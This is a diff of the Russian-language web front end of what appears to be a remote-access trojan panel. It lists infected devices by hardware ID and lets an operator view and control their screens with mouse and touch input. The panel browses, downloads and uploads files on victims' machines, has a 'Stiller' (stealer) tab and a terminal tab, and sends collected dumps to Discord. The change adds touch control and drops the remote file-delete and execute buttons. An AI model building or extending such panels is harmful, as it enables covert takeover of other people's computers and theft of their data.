   $("#screen").style.display = "none";
-  $("#screenEmpty").style.display = "block";
-  $("#screenEmpty").textContent = "Поток не запущен";
+  $("#screenEmpty").style.display = "flex";
+  $("#screenEmpty").innerHTML = 'Поток не запущен<br><small style="font-size:12px; opacity:0.6;">Нажмите "Начать поток"</small>';
   renderAgents();
   updateDevStatusCard();
 
-  // Restore chat history for this device
   const chatLog = $("#chatLog");
   const empty = document.getElementById("chatEmpty");
   chatLog.innerHTML = "";
@@ -836,17 +769,8 @@ function select(hwid){
   $("#fsList").innerHTML = '<div class="fs-empty">Загрузка…</div>';
   fsCwd = ""; fsParent = null;
   sock.emit("subscribe", { hwid });
-  fetchLogs(hwid);
   fsList("");
   toast(`Устройство: ${a ? a.hostname : hwid}`, "info");
-}
-
-async function fetchLogs(hwid){
-  try{
-    const r = await fetch(`/api/logs/${encodeURIComponent(hwid)}`, { headers:{ "X-Token": token } });
-    const j = await r.json();
-    (j.logs || []).forEach(l => addLog(l.text, l.level, l.ts));
-  }catch(e){}
 }
 
 /* ───────────────────────── commands ───────────────────────── */
@@ -874,6 +798,8 @@ setInterval(() => { $("#fps").textContent = frames + " fps"; frames = 0; }, 1000
 
 const scr = $("#screen");
 let movePending = false, lastXY = null;
+
+// Поддержка мыши
 scr.addEventListener("mousemove", e => {
   if(!current || !streaming) return;
   const r = scr.getBoundingClientRect();
@@ -901,6 +827,30 @@ scr.addEventListener("wheel", e => {
   cmd("mouse:scroll", { dy: e.deltaY > 0 ? -1 : 1 });
 }, { passive: false });
 
+// Поддержка сенсорных экранов (Mobile)
+scr.addEventListener("touchstart", e => {
+  if(!current || !streaming) return;
+  e.preventDefault();
+  const touch = e.touches[0];
+  const r = scr.getBoundingClientRect();
+  cmd("mouse:click", {
+    x: (touch.clientX - r.left) / r.width,
+    y: (touch.clientY - r.top) / r.height,
+    button: "left"
+  });
+}, { passive: false });
+
+scr.addEventListener("touchmove", e => {
+  if(!current || !streaming) return;
+  e.preventDefault();
+  const touch = e.touches[0];
+  const r = scr.getBoundingClientRect();
+  cmd("mouse:move", { 
+    x: (touch.clientX - r.left) / r.width, 
+    y: (touch.clientY - r.top) / r.height 
+  });
+}, { passive: false });
+
 function sendText(){
   const t = $("#typeBox").value;
   if(!t) return;
@@ -918,21 +868,13 @@ function fsList(path){
 function fsHandle(d){
   if(d.kind === "list"){ fsRender(d); return; }
   if(d.kind === "download"){
-    toast(d.ok ? `Файл отправлен: ${d.name} (${fmtSize(d.size)})` : `Ошибка: ${d.error || "?"}`, d.ok ? "ok" : "err");
+    toast(d.ok ? `Файл отправлен: ${d.name}` : `Ошибка: ${d.error || "?"}`, d.ok ? "ok" : "err");
     return;
   }
   if(d.kind === "upload"){
     toast(d.ok ? `Залито: ${d.path}` : `Ошибка заливки: ${d.error || "?"}`, d.ok ? "ok" : "err");
     if(d.ok) fsList(fsCwd);
     return;
-  }
-  if(d.kind === "delete"){
-    toast(d.ok ? `Удалено: ${d.path}` : `Ошибка удаления: ${d.error || "?"}`, d.ok ? "ok" : "err");
-    if(d.ok) fsList(fsCwd);
-    return;
-  }
-  if(d.kind === "exec"){
-    toast(d.ok ? `Запущено: ${d.path} (pid ${d.pid || "?"})` : `Ошибка запуска: ${d.error || "?"}`, d.ok ? "ok" : "err");
   }
 }
 
@@ -949,7 +891,7 @@ function fsRender(d){
   for(const e of d.entries){
     const row = document.createElement("div");
     row.className = "fs-row";
-    const meta = e.dir ? "" : `${fmtSize(e.size)} · ${esc(e.mtime || "")}`;
+    const meta = e.dir ? "" : `${fmtSize(e.size)}`;
     row.innerHTML = `
       <span class="ic">${e.dir ? "📁" : "📄"}</span>
       <span class="nm" title="${esc(e.path)}">${esc(e.name)}</span>
@@ -961,29 +903,10 @@ function fsRender(d){
     if(!e.dir){
       const dl = document.createElement("button");
       dl.textContent = "⬇";
-      dl.title = "Скачать на сервер";
+      dl.style.padding = "4px 8px";
       dl.onclick = () => cmd("file:download", { path: e.path });
       row.appendChild(dl);
-
-      if(/\.(exe|bat|cmd|msi|ps1)$/i.test(e.name)){
-        const ex = document.createElement("button");
-        ex.textContent = "▶";
-        ex.title = "Запустить";
-        ex.onclick = () => {
-          const args = prompt("Аргументы (можно пусто):", "") || "";
-          cmd("file:exec", { path: e.path, args });
-        };
-        row.appendChild(ex);
-      }
     }
-    const del = document.createElement("button");
-    del.textContent = "✕";
-    del.className = "danger";
-    del.title = "Удалить";
-    del.onclick = () => {
-      if(confirm(`Удалить ${e.path}?`)) cmd("file:delete", { path: e.path, recursive: e.dir });
-    };
-    row.appendChild(del);
     box.appendChild(row);
   }
 }
@@ -995,15 +918,15 @@ async function fsUpload(){
   const inp = $("#fsFile");
   const f = inp.files[0];
   if(!f){ toast("Выбери файл", "err"); return; }
-  toast("Заливаю на сервер…", "info");
+  toast("Загрузка на сервер…", "info");
   const fd = new FormData();
   fd.append("file", f);
   try{
     const r = await fetch("/api/stage", { method:"POST", headers:{ "X-Token": token }, body: fd });
     const j = await r.json();
-    if(!j.ok){ toast("Стейджинг не удался", "err"); return; }
+    if(!j.ok){ toast("Ошибка стейджинга", "err"); return; }
     cmd("file:upload", { url: j.url, dir: fsCwd || "%TEMP%", name: f.name });
-    toast("Отправил агенту команду загрузки", "ok");
+    toast("Команда загрузки отправлена", "ok");
     inp.value = "";
   }catch(e){ toast("Ошибка сети", "err"); }
 }
@@ -1014,7 +937,7 @@ function addShots(shots){
   for(const d of shots){
     const el = document.createElement("div");
     el.className = "shot";
-    el.innerHTML = `<img src="${d.img}" alt=""><div class="cap">${esc(d.title || "клик")} · ${esc(d.x)},${esc(d.y)} · ${esc(d.ts || "")}</div>`;
+    el.innerHTML = `<img src="${d.img}" alt=""><div class="cap">${esc(d.title || "клик")} · ${esc(d.ts || "")}</div>`;
     el.onclick = () => {
       $("#lightboxImg").src = d.img;
       $("#lightbox").classList.add("on");
@@ -1043,12 +966,11 @@ function addLog(text, level = "info", ts = ""){
   while(t.children.length > 900) t.removeChild(t.firstChild);
 }
 
-/* ───────────────────────── CHAT (fixed) ───────────────────────── */
+/* ───────────────────────── CHAT ───────────────────────── */
 function saveChatMsg(text, who, url){
   if(!current) return;
   if(!chatHistories[current]) chatHistories[current] = [];
   chatHistories[current].push({ text, who, url });
-  // Limit history to 200 messages per device
   if(chatHistories[current].length > 200) chatHistories[current].shift();
 }
 
@@ -1068,13 +990,13 @@ async function sendChatFile(e){
   if(!current){ toast("Выбери устройство", "err"); e.target.value = ""; return; }
   const f = e.target.files[0];
   if(!f) return;
-  toast("Заливаю файл в чат…", "info");
+  toast("Загрузка файла…", "info");
   const fd = new FormData();
   fd.append("file", f);
   try{
     const r = await fetch("/api/stage", { method:"POST", headers:{ "X-Token": token }, body: fd });
     const j = await r.json();
-    if(!j.ok){ toast("Стейджинг не удался", "err"); return; }
+    if(!j.ok){ toast("Ошибка стейджинга", "err"); return; }
     cmd("chat:file", { url: j.url, name: f.name });
     pushChat(f.name, "me", j.url);
     saveChatMsg(f.name, "me", j.url);
@@ -1092,12 +1014,13 @@ function pushChat(text, who, url, silent = false){
 
   const time = document.createElement("span");
   time.className = "time";
-  time.textContent = new Date().toLocaleTimeString();
+  time.textContent = new Date().toLocaleTimeString([], {hour: '2-digit', minute:'2-digit'});
 
   if(url){
     const a = document.createElement("a");
     a.href = url; a.target = "_blank"; a.rel = "noopener";
-    a.innerHTML = `<span class="file-icon">📎</span>${esc(text)}`;
+    a.innerHTML = `<span style="font-size:16px; margin-right:6px;">📎</span>${esc(text)}`;
+    a.style.color = "inherit"; a.style.textDecoration = "none";
     el.appendChild(a);
   } else {
     el.textContent = text;
@@ -1106,20 +1029,17 @@ function pushChat(text, who, url, silent = false){
   box.appendChild(el);
   box.scrollTop = box.scrollHeight;
 
-  // Remove empty message elements (bubbles)
   while(box.querySelectorAll('.bub').length > 300) box.querySelector('.bub').remove();
 }
 
-/* ───────────────────────── дамп ───────────────────────── */
+/* ───────────────────────── дамп и статистика ───────────────────────── */
 async function dumpAll(){
   if(!current){ toast("Выбери устройство", "err"); return; }
   toast("Собираю дамп…", "info");
   try{
-    const r = await fetch(`/api/dump/${encodeURIComponent(current)}`, {
-      method:"POST", headers:{ "X-Token": token }
-    });
+    const r = await fetch(`/api/dump/${encodeURIComponent(current)}`, { method:"POST", headers:{ "X-Token": token } });
     const j = await r.json();
-    toast(j.ok ? `Дамп отправлен в Discord (${fmtSize(j.size)})` : (j.error || "Ошибка"), j.ok ? "ok" : "err");
+    toast(j.ok ? `Дамп отправлен в Discord` : (j.error || "Ошибка"), j.ok ? "ok" : "err");
   }catch(e){ toast("Ошибка сети", "err"); }
 }
 
@@ -1131,7 +1051,6 @@ async function webhookTest(){
   }catch(e){ toast("Ошибка сети", "err"); }
 }
 
-/* ───────────────────────── статистика ───────────────────────── */
 async function loadStats(){
   try{
     const r = await fetch("/api/stats24h", { headers:{ "X-Token": token } });
@@ -1145,7 +1064,7 @@ function drawChart(buckets){
   const cv = $("#chart");
   const ctx = cv.getContext("2d");
   const W = cv.width, H = cv.height;
-  const padL = 46, padB = 26, padT = 14, padR = 10;
+  const padL = 40, padB = 26, padT = 14, padR = 10;
   ctx.clearRect(0, 0, W, H);
 
   const maxVal = Math.max(4, ...buckets.map(b => Math.max(b.online, b.total)));
@@ -1154,36 +1073,29 @@ function drawChart(buckets){
   const y = v => padT + plotH - (plotH * v) / maxVal;
 
   ctx.strokeStyle = "rgba(255,255,255,.06)";
-  ctx.fillStyle = "#8b98b0";
-  ctx.font = "16px Inter";
-  ctx.lineWidth = 1;
+  ctx.fillStyle = "#94a3b8";
+  ctx.font = "12px Inter";
   for(let g = 0; g <= 4; g++){
     const val = (maxVal * g) / 4;
     const yy = y(val);
     ctx.beginPath(); ctx.moveTo(padL, yy); ctx.lineTo(W - padR, yy); ctx.stroke();
-    ctx.fillText(Math.round(val), 8, yy + 6);
+    ctx.fillText(Math.round(val), 8, yy + 4);
   }
 
   if(!buckets.length){
-    ctx.fillStyle = "#8b98b0";
+    ctx.fillStyle = "#94a3b8";
     ctx.fillText("Нет данных", padL + 20, padT + plotH / 2);
     return;
   }
 
-  ctx.beginPath();
-  ctx.strokeStyle = "rgba(139,152,176,.75)";
-  ctx.lineWidth = 2;
-  buckets.forEach((b, i) => i ? ctx.lineTo(x(i), y(b.total)) : ctx.moveTo(x(i), y(b.total)));
-  ctx.stroke();
-
   const grad = ctx.createLinearGradient(0, padT, 0, padT + plotH);
-  grad.addColorStop(0, "rgba(34,197,94,.42)");
-  grad.addColorStop(1, "rgba(34,197,94,0)");
+  grad.addColorStop(0, "rgba(16,185,129,.3)");
+  grad.addColorStop(1, "rgba(16,185,129,0)");
 
   ctx.beginPath();
   buckets.forEach((b, i) => i ? ctx.lineTo(x(i), y(b.online)) : ctx.moveTo(x(i), y(b.online)));
-  ctx.strokeStyle = "#22c55e";
-  ctx.lineWidth = 3;
+  ctx.strokeStyle = "#10b981";
+  ctx.lineWidth = 2;
   ctx.stroke();
   ctx.lineTo(x(buckets.length - 1), padT + plotH);
   ctx.lineTo(x(0), padT + plotH);
@@ -1191,19 +1103,12 @@ function drawChart(buckets){
   ctx.fillStyle = grad;
   ctx.fill();
 
-  ctx.fillStyle = "#8b98b0";
-  ctx.font = "16px Inter";
-  ctx.fillText("-24ч", padL, H - 8);
-  ctx.fillText("сейчас", W - padR - 60, H - 8);
-
   const peak = Math.max(0, ...buckets.map(b => b.online));
-  const avg = buckets.reduce((s, b) => s + b.online, 0) / buckets.length;
   const totalNow = buckets[buckets.length - 1].total;
-  $("#statsSummary").textContent =
-    `Пик онлайн: ${peak.toFixed(1)} · Среднее: ${avg.toFixed(2)} · Устройств в базе: ${totalNow}`;
+  $("#statsSummary").textContent = `Пик онлайн: ${peak} · Устройств в базе: ${totalNow}`;
 }
 
-/* ───────────────────────── theme / music ───────────────────────── */
+/* ───────────────────────── theme / utils ───────────────────────── */
 function setTheme(t){
   document.documentElement.dataset.theme = t;
   localStorage.setItem("br_theme", t);
@@ -1211,18 +1116,29 @@ function setTheme(t){
   const btn = document.getElementById("th-" + t);
   if(btn) btn.classList.add("primary");
 }
-function loadTrack(e){
-  const f = e.target.files[0];
-  if(!f) return;
-  const p = $("#player");
-  p.src = URL.createObjectURL(f);
-  p.play().catch(() => {});
+
+function esc(s){
+  return String(s ?? "").replace(/[&<>"']/g, c => ({ "&":"&amp;", "<":"&lt;", ">":"&gt;", '"':"&quot;", "'":"&#39;" }[c]));
+}
+function fmtSize(b){
+  b = +b || 0;
+  if(b < 1024) return b + " Б";
+  if(b < 1048576) return (b / 1024).toFixed(1) + " КБ";
+  if(b < 1073741824) return (b / 1048576).toFixed(1) + " МБ";
+  return (b / 1073741824).toFixed(2) + " ГБ";
+}
+function toast(text, level = "info"){
+  const el = document.createElement("div");
+  el.className = "toast " + level;
+  el.textContent = text;
+  $("#toasts").appendChild(el);
+  setTimeout(() => { el.classList.add("out"); setTimeout(() => el.remove(), 300); }, 3500);
 }
 
 /* ───────────────────────── sidebar tabs ───────────────────────── */
 const tabNames = {
   remote: "🖥️ Экран", term: "💻 Терминал", files: "📁 Файлы", clicks: "🖱️ Клики",
-  steal: "🔐 Стиллер", sys: "⚙️ Система", chat: "💬 Чат", stats: "📊 Статистика", set: "🎨 Настройки"
+  steal: "🔐 Стиллер", sys: "⚙️ Система", chat: "💬 Чат", stats: "📊 Статы", set: "🎨 Настройки"
 };
 
 document.querySelectorAll("#sideTabs button").forEach(b => {
@@ -1240,26 +1156,6 @@ document.querySelectorAll("#sideTabs button").forEach(b => {
     }
   };
 });
-
-/* ───────────────────────── utils ───────────────────────── */
-function esc(s){
-  return String(s ?? "").replace(/[&<>"']/g, c =>
-    ({ "&":"&amp;", "<":"&lt;", ">":"&gt;", '"':"&quot;", "'":"&#39;" }[c]));
-}
-function fmtSize(b){
-  b = +b || 0;
-  if(b < 1024) return b + " Б";
-  if(b < 1048576) return (b / 1024).toFixed(1) + " КБ";
-  if(b < 1073741824) return (b / 1048576).toFixed(1) + " МБ";
-  return (b / 1073741824).toFixed(2) + " ГБ";
-}
-function toast(text, level = "info"){
-  const el = document.createElement("div");
-  el.className = "toast " + level;
-  el.textContent = text;
-  $("#toasts").appendChild(el);
-  setTimeout(() => { el.classList.add("out"); setTimeout(() => el.remove(), 300); }, 3800);
-}
 
 /* ───────────────────────── старт ───────────────────────── */
 if(token) boot();
